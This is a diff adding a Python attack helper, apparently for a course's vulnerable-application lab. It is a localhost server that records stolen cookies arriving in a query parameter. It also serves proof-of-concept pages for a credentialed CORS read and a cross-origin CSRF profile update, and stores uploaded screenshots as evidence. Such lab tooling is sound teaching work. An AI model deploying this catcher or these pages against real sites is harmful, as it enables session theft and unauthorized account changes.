@@ -1,0 +1,52 @@
+"""Local-only cookie catcher for the CY-351 vulnerable-branch lab."""
+from http.server import BaseHTTPRequestHandler, HTTPServer
+from pathlib import Path
+from urllib.parse import urlparse, parse_qs
+
+OUT = Path(__file__).with_name("cookie-capture.txt")
+
+class Handler(BaseHTTPRequestHandler):
+    def do_POST(self):
+        targets = {
+            "/screenshot/xss": "doctor-dashboard-xss.jpg",
+            "/screenshot/csrf": "csrf-cross-origin.jpg",
+        }
+        if self.path not in targets:
+            self.send_error(404)
+            return
+        body = self.rfile.read(int(self.headers.get("Content-Length", "0")))
+        Path(__file__).with_name(targets[self.path]).write_bytes(body)
+        self.send_response(201)
+        self.end_headers()
+
+    def do_GET(self):
+        if self.path == "/cors":
+            page = b'''<!doctype html><meta charset="utf-8"><title>Local CORS PoC</title>
+<h1>Local credentialed CORS PoC</h1><pre id="result">Reading authenticated profile...</pre>
+<script>fetch("http://localhost:5000/api/users/me",{credentials:"include"}).then(async r=>{let j=await r.json();document.querySelector("#result").textContent="HTTP "+r.status+" authenticated username="+j.user.username+"; role="+j.user.role}).catch(e=>document.querySelector("#result").textContent=String(e));</script>'''
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.send_header("Content-Length", str(len(page)))
+            self.end_headers()
+            self.wfile.write(page)
+            return
+        if self.path == "/csrf":
+            page = b'''<!doctype html><meta charset="utf-8"><title>Local CSRF PoC</title>
+<h1>Local cross-origin CSRF PoC</h1><pre id="result">Sending cookie-authenticated profile update...</pre>
+<script>fetch("http://localhost:5000/api/users/me",{method:"PUT",credentials:"include",headers:{"Content-Type":"application/json"},body:JSON.stringify({phone:"csrf-proof"})}).then(async r=>{let j=await r.json();document.querySelector("#result").textContent="HTTP "+r.status+" "+j.message+"; phone="+j.user.phone}).catch(e=>document.querySelector("#result").textContent=String(e));</script>'''
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.send_header("Content-Length", str(len(page)))
+            self.end_headers()
+            self.wfile.write(page)
+            return
+        values = parse_qs(urlparse(self.path).query)
+        captured = values.get("c", [""])[0]
+        OUT.write_text(captured + "\n", encoding="utf-8")
+        self.send_response(204)
+        self.end_headers()
+
+    def log_message(self, fmt, *args):
+        OUT.open("a", encoding="utf-8").write("HTTP " + (fmt % args) + "\n")
+
+HTTPServer(("127.0.0.1", 8000), Handler).serve_forever()
